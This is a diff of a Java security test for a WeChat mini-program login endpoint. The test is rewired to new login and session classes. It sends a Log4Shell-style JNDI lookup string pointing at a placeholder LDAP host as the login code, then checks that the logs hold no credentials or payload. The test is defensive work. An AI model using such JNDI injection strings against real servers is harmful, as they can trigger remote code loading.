@@ -1,7 +1,8 @@
 package cn.jualn.miniapp.third.wx.client;
 
-import cn.jualn.miniapp.module.auth.controller.AuthController;
-import cn.jualn.miniapp.module.auth.service.impl.AuthServiceImpl;
+import cn.jualn.miniapp.module.auth.web.login.AuthController;
+import cn.jualn.miniapp.module.auth.service.login.MiniProgramLogin;
+import cn.jualn.miniapp.module.auth.service.session.OrdinarySessions;
 import ch.qos.logback.classic.Logger;
 import ch.qos.logback.classic.spi.ILoggingEvent;
 import ch.qos.logback.classic.spi.ThrowableProxyUtil;
@@ -89,9 +90,10 @@ class WxLoginSecurityTest {
     @Test void loginProviderFailureLogsCodeWithoutCredentialOrPayload() throws Exception {
         String code = "${jndi:ldap://example.invalid/probe}";
         reply = "{\"errcode\":40029,\"errmsg\":\"synthetic-secret echoed provider detail\"}";
-        var identities = mock(cn.jualn.miniapp.module.user.service.UserWechatIdentityService.class);
-        var accounts = mock(cn.jualn.miniapp.module.user.service.UserAccountService.class);
-        MockMvc mvc = MockMvcBuilders.standaloneSetup(new AuthController(new AuthServiceImpl(client, identities, accounts), mock(cn.jualn.miniapp.module.auth.service.LoginAttemptLimiter.class)))
+        var identities = mock(cn.jualn.miniapp.module.user.service.identity.LoginAccounts.class);
+        var accounts = mock(cn.jualn.miniapp.module.user.service.account.UserAccountService.class);
+        var sessions = new OrdinarySessions(accounts);
+        MockMvc mvc = MockMvcBuilders.standaloneSetup(new AuthController(new MiniProgramLogin(client, identities, sessions), sessions, mock(cn.jualn.miniapp.module.auth.service.login.LoginAttemptLimiter.class)))
                 .setControllerAdvice(new GlobalExceptionHandler()).build();
         for (String route : new String[]{"/v1/auth", "/v1/auth/login"}) {
             mvc.perform(post(route).contentType(MediaType.APPLICATION_JSON)
